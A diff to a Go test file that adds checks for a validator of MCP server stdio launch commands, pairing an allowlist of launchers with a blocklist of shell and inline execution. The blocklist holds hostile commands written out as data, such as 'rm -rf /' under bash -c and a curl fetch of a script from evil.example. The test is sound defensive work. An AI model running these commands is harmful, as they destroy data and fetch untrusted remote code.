@@ -62,6 +62,30 @@ func TestValidateMCPServer(t *testing.T) {
 		r := UpdateMCPServerReq{Name: "天气", Transport: "http", URL: "http://x/mcp"}
 		assert.ErrorContains(t, r.Validate(), "id 必填")
 	})
+	t.Run("stdio 命令白名单与 Shell/内联执行黑名单校验（pml P0-01）", func(t *testing.T) {
+		valid := []string{
+			"uvx mcp-weather",
+			"npx -y @modelcontextprotocol/server-filesystem /tmp",
+			"/usr/bin/python3 /app/mcp_server.py",
+			"node /app/server.js",
+		}
+		for _, cmd := range valid {
+			assert.NoError(t, ValidateStdioCommand(cmd), "cmd=%q 应放行", cmd)
+		}
+		invalid := []string{
+			"",
+			"bash -c 'rm -rf /'",
+			"/bin/sh -c id",
+			"zsh -c ls",
+			"curl http://evil.example/a.sh",
+			"python3 -c 'import os; os.system(\"id\")'",
+			"node -e 'process.exit(1)'",
+			"node --eval '1+1'",
+		}
+		for _, cmd := range invalid {
+			assert.Error(t, ValidateStdioCommand(cmd), "cmd=%q 必须被拒绝", cmd)
+		}
+	})
 }
 
 func TestRunToolReqValidate(t *testing.T) {
